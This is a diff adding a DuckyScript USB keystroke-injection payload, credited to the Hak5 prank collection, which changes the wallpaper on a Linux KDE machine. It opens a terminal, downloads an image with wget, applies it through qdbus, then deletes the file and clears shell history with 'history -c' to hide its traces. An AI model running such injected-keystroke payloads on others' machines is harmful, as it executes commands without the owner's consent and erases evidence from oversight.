@@ -1,0 +1,18 @@
+REM Title: Change Desktop Wallpaper
+REM Author: Aleff
+REM Source: https://github.com/hak5/usbrubberducky-payloads
+REM Original: prank/ChangeDesktopWallpaper_LinuxKDE
+REM Adapted for CINDER DuckyScript 1.0 (variables expanded)
+REM Target: Linux / KDE Plasma
+REM Requirements: terminal shortcut, wget, qdbus, Internet
+DELAY 1000
+CTRL ALT t
+DELAY 2000
+STRING wget -q -O /tmp/cinder-wallpaper.jpg https://picsum.photos/1920/1080
+ENTER
+DELAY 3000
+STRING qdbus org.kde.plasmashell /PlasmaShell org.kde.PlasmaShell.evaluateScript 'var allDesktops = desktops();for (i=0;i<allDesktops.length;i++) {d = allDesktops[i]; d.wallpaperPlugin = "org.kde.image";d.currentConfigGroup = Array("Wallpaper", "org.kde.image", "General");d.writeConfig("Image", "file:///tmp/cinder-wallpaper.jpg")}'
+ENTER
+DELAY 1000
+STRING rm -f /tmp/cinder-wallpaper.jpg; history -c
+ENTER
